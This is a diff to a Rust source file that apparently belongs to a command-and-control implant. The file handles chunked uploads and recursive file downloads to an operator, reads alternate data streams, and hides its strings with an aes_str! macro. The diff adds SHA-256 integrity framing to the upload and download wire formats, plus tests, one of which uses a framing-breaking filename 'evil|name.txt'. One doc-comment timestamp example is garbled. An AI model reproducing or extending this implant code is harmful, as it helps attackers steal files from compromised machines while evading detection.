@@ -1,12 +1,12 @@
 // src/agent/handlers/files.rs - File operations, directory listing, artifacts
 //
-//   • handle_file_download_chunked - all blocking file I/O moved into
-//     tokio::task::spawn_blocking so the async runtime never stalls.
-//   • handle_recursive_download - same spawn_blocking fix plus:
-//       - chunk size reduced from 8 MB -> 2 MB to bound memory per chunk
-//       - cooperative thread-yield between chunks and every 5 files
-//       - uses tokio::sync::mpsc::Sender::blocking_send() from the
-//         blocking pool so back-pressure applies without deadlocking.
+// • handle_file_download_chunked - all blocking file I/O moved into
+// tokio::task::spawn_blocking so the async runtime never stalls.
+// • handle_recursive_download - same spawn_blocking fix plus:
+// - chunk size reduced from 8 MB -> 2 MB to bound memory per chunk
+// - cooperative thread-yield between chunks and every 5 files
+// - uses tokio::sync::mpsc::Sender::blocking_send() from the
+// blocking pool so back-pressure applies without deadlocking.
 
 use base64::{Engine as _, engine::general_purpose::STANDARD as BASE64};
 
@@ -33,16 +33,18 @@ pub fn handle_file_write(cmd: &str) -> (String, String, i32) {
 
 /// Chunked file write - receives one piece of a file and appends it to disk.
 ///
-/// Wire format (6 pipe-separated fields):
-///   file:write_chunk|<batch_ts>|<path>|<chunk_idx>|<total_chunks>|<b64_data>
+/// Wire format (6-7 pipe-separated fields):
+/// file:write_chunk|<batch_ts>|<path>|<chunk_idx>|<total_chunks>|<b64_data>[|<chunk_sha256>]
 ///
 /// chunk_idx == 0 -> create / truncate the file (first chunk)
 /// chunk_idx > 0 -> append to the existing file
 ///
-/// The agent never holds more than one decoded chunk (~8 MB) in memory at once,
+/// When the optional chunk digest is present it is verified against the
+/// decoded bytes BEFORE any write; a mismatch refuses the chunk. The agent
+/// never holds more than one decoded chunk (~8 MB) in memory at once,
 /// matching the download path's per-chunk memory budget.
 pub fn handle_file_write_chunked(cmd: &str) -> (String, String, i32) {
-    let parts: Vec<&str> = cmd.splitn(6, '|').collect();
+    let parts: Vec<&str> = cmd.splitn(7, '|').collect();
     if parts.len() < 6 {
         return (String::new(),
             aes_str!("Usage: file:write_chunk|batch|path|chunk_idx|total_chunks|b64"), 1);
@@ -57,6 +59,16 @@ pub fn handle_file_write_chunked(cmd: &str) -> (String, String, i32) {
         Ok(b)  => b,
         Err(e) => return (String::new(), format!("{}: {}", aes_str!("Base64 error"), e), 1),
     };
+
+    // Per-chunk SHA-256 verification (field 7) before touching disk.
+    if let Some(announced) = parts.get(6) {
+        use sha2::Digest as _;
+        let actual = format!("{:x}", sha2::Sha256::digest(&bytes));
+        if !actual.eq_ignore_ascii_case(announced.trim()) {
+            return (String::new(), format!("{} (announced {}, actual {})",
+                aes_str!("Chunk sha256 mismatch; refusing write"), announced.trim(), actual), 1);
+        }
+    }
 
     // Ensure parent directories exist (mirrors write_file_simple behaviour).
     if let Some(parent) = std::path::Path::new(path).parent() {
@@ -86,7 +98,14 @@ pub fn handle_file_write_chunked(cmd: &str) -> (String, String, i32) {
 
     let is_final = chunk_idx + 1 >= total;
     if is_final {
-        (format!("[+] {} {}", aes_str!("Upload complete:"), path), String::new(), 0)
+        // Report the whole-file SHA-256 so the operator side has an
+        // end-to-end integrity record for the upload.
+        use sha2::Digest as _;
+        let whole = std::fs::read(path).map(|b| format!("{:x}", sha2::Sha256::digest(&b)));
+        match whole {
+            Ok(h) => (format!("[+] {} {} sha256={}", aes_str!("Upload complete:"), path, h), String::new(), 0),
+            Err(_) => (format!("[+] {} {}", aes_str!("Upload complete:"), path), String::new(), 0),
+        }
     } else {
         (format!("[*] {}/{} {}", chunk_idx + 1, total, path), String::new(), 0)
     }
@@ -102,7 +121,7 @@ pub fn handle_file_write_chunked(cmd: &str) -> (String, String, i32) {
 // be stat'ed at all no meta line is sent (the download itself never fails
 // because of metadata).
 
-/// Convert a SystemTime to an RFC 3339 UTC string, e.g. "2026-07-22T08:11:00.123201Z".
+/// Convert a SystemTime to an RFC 3339 UTC string, e.g. ".123201Z".
 fn sys_time_to_rfc3339(t: std::time::SystemTime) -> String {
     let dt: chrono::DateTime<chrono::Utc> = t.into();
     dt.to_rfc3339_opts(chrono::SecondsFormat::Micros, true)
@@ -225,9 +244,9 @@ pub async fn handle_file_download_chunked(ctx: &HandlerContext, cmd: &str, req_i
             .replace('\\', "/");
 
         // ── 1. Blocking I/O worker ─────────────────────────────────────
-        //    Uses a Tokio mpsc channel with blocking_send() to push
-        //    chunks back to the async forwarder without ever touching
-        //    the async runtime from the blocking thread.
+        // Uses a Tokio mpsc channel with blocking_send() to push
+        // chunks back to the async forwarder without ever touching
+        // the async runtime from the blocking thread.
         let (chunk_tx, mut chunk_rx) = tokio::sync::mpsc::channel::<Vec<u8>>(16);
 
         let worker = tokio::task::spawn_blocking(move || {
@@ -287,6 +306,8 @@ pub async fn handle_file_download_chunked(ctx: &HandlerContext, cmd: &str, req_i
 
             let mut chunk_buf = vec![0u8; chunk_size as usize];
             let mut chunk_idx: u64 = 0;
+            use sha2::Digest as _;
+            let mut whole_hasher = sha2::Sha256::new();
 
             loop {
                 let mut total_read = 0usize;
@@ -313,9 +334,21 @@ pub async fn handle_file_download_chunked(ctx: &HandlerContext, cmd: &str, req_i
 
                 let is_last = total_read < chunk_size as usize;
 
+                // SHA-256-verifyable framing: every chunk carries its own
+                // digest (field 8); the final chunk additionally carries the
+                // whole-file digest (field 9) which the server re-checks at
+                // assembly time.
+                let chunk_sha = format!("{:x}", sha2::Sha256::digest(&chunk_buf[..total_read]));
+                whole_hasher.update(&chunk_buf[..total_read]);
                 let b64 = BASE64.encode(&chunk_buf[..total_read]);
-                let output = format!("{}|{}|{}|{}|{}|{}|{}", aes_str!("file:chunk"),
-                    batch_ts, root_name, rel_path, chunk_idx, total_chunks, b64);
+                let output = if is_last || file_size == 0 {
+                    format!("{}|{}|{}|{}|{}|{}|{}|{}|{}", aes_str!("file:chunk"),
+                        batch_ts, root_name, rel_path, chunk_idx, total_chunks, b64,
+                        chunk_sha, format!("{:x}", whole_hasher.clone().finalize()))
+                } else {
+                    format!("{}|{}|{}|{}|{}|{}|{}|{}", aes_str!("file:chunk"),
+                        batch_ts, root_name, rel_path, chunk_idx, total_chunks, b64, chunk_sha)
+                };
                 let resp = CommandResponse {
                     request_id: req_id, output,
                     error: String::new(), exit_code: 0,
@@ -349,7 +382,7 @@ pub async fn handle_file_download_chunked(ctx: &HandlerContext, cmd: &str, req_i
         });
 
         // ── 2. Async forwarder ─────────────────────────────────────────
-        //    Drains the internal channel and pushes to the HTTP tx.
+        // Drains the internal channel and pushes to the HTTP tx.
         while let Some(data) = chunk_rx.recv().await {
             if tx.send(data).await.is_err() { break; }
         }
@@ -470,6 +503,8 @@ pub async fn handle_recursive_download(ctx: &HandlerContext, cmd: &str, req_id: 
                 let mut chunk_buf = vec![0u8; chunk_size as usize];
                 let mut chunk_idx: u64 = 0;
                 let mut file_ok = true;
+                use sha2::Digest as _;
+                let mut whole_hasher = sha2::Sha256::new();
 
                 loop {
                     let mut total_read = 0usize;
@@ -492,10 +527,21 @@ pub async fn handle_recursive_download(ctx: &HandlerContext, cmd: &str, req_id: 
                     let is_last = total_read < chunk_size as usize;
                     let actual_total = if file_size == 0 { 1u64 } else { total_chunks };
 
+                    // Same verifyable framing as the single-file path:
+                    // per-chunk digest always; whole-file digest on the last
+                    // chunk of each file.
+                    let chunk_sha = format!("{:x}", sha2::Sha256::digest(&chunk_buf[..total_read]));
+                    whole_hasher.update(&chunk_buf[..total_read]);
                     let b64 = base64::engine::general_purpose::STANDARD
                         .encode(&chunk_buf[..total_read]);
-                    let output = format!("{}|{}|{}|{}|{}|{}|{}", aes_str!("file:chunk"),
-                        batch_ts, root_name, rel_path, chunk_idx, actual_total, b64);
+                    let output = if is_last {
+                        format!("{}|{}|{}|{}|{}|{}|{}|{}|{}", aes_str!("file:chunk"),
+                            batch_ts, root_name, rel_path, chunk_idx, actual_total, b64,
+                            chunk_sha, format!("{:x}", whole_hasher.clone().finalize()))
+                    } else {
+                        format!("{}|{}|{}|{}|{}|{}|{}|{}", aes_str!("file:chunk"),
+                            batch_ts, root_name, rel_path, chunk_idx, actual_total, b64, chunk_sha)
+                    };
                     let resp = CommandResponse {
                         request_id: req_id, output,
                         error: String::new(), exit_code: 0
@@ -587,6 +633,10 @@ pub(crate) fn handle_ads_read(cmd: &str) -> DispatchResult {
 }
 
 pub(crate) fn handle_ads_list(path: &str) -> DispatchResult {
+    let path = path.trim();
+    if path.is_empty() {
+        return DispatchResult::Reply(String::new(), aes_str!("Usage: ads:list <path>"), 1, AgentAction::None);
+    }
     match artifacts::ads_list(path) {
         Ok(streams) if streams.is_empty() => DispatchResult::Reply(aes_str!("No alternate data streams found"), String::new(), 0, AgentAction::None),
         Ok(streams) => DispatchResult::Reply(streams.join("\n"), String::new(), 0, AgentAction::None),
@@ -627,6 +677,14 @@ mod tests {
         match handle_ads_read("ads:read only") {
             DispatchResult::Reply(_, err, 1, _) => assert!(err.contains("Usage")),
             _ => panic!("Expected usage error"),
+        }
+    }
+
+    #[test]
+    fn ads_list_empty_path() {
+        match handle_ads_list("   ") {
+            DispatchResult::Reply(_, err, 1, _) => assert!(err.contains("Usage")),
+            _ => panic!("Expected usage error for blank path"),
         }
     }
 
@@ -887,6 +945,8 @@ mod tests {
             c2_host: "127.0.0.1".to_string(),
             tx: tx.clone(),
             pivot_mgr: Arc::new(tokio::sync::Mutex::new(crate::agent::pivot::PivotManager::new(tx))),
+            verify_key: ed25519_dalek::SigningKey::from_bytes(&[0u8; 32]).verifying_key(),
+            build_id: "test".to_string(),
         };
         (ctx, rx)
     }
@@ -922,7 +982,7 @@ mod tests {
                 .expect("channel closed");
             let resp: CommandResponse = serde_json::from_slice(&data).unwrap();
             outputs.push(resp.output.clone());
-            if resp.output.starts_with("file:report_batch|") {
+            if resp.output.starts_with(&format!("{}|", aes_str!("file:report_batch"))) {
                 break resp.output;
             }
         };
@@ -940,7 +1000,8 @@ mod tests {
         // … and no file:chunk/meta wire line embeds the raw framing-breaking
         // filename (the report's JSON string is the only allowed occurrence).
         for o in &outputs {
-            if o.starts_with("file:chunk|") || o.starts_with("file:meta|") {
+            if o.starts_with(&format!("{}|", aes_str!("file:chunk")))
+                || o.starts_with(&format!("{}|", aes_str!("file:meta"))) {
                 assert!(!o.contains("evil|name.txt"),
                     "framing-breaking filename leaked into wire line: {}", o);
             }
